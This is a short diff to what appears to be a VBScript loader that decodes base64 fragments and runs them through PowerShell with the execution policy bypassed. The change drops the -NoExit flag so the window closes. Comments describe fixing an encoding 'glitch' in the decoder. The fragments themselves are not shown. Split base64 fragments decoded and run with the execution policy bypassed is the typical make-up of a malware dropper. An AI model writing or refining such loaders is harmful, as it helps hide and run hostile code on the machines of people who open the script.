@@ -22,7 +22,7 @@ fragments = Array( _
 )
 
 ' FIX: Changed [System.Text.Encoding]::Unicode to [System.Text.Encoding]::UTF8
-decoder = "powershell.exe -NoExit -ExecutionPolicy Bypass -Command "
+decoder = "powershell.exe -ExecutionPolicy Bypass -Command "
 
 ' The decoder now uses UTF8 to prevent the Chinese character glitch
 finalCmd = decoder & """$d={param($b)[System.Text.Encoding]::UTF8.GetString([System.Convert]::FromBase64String($b))}; "
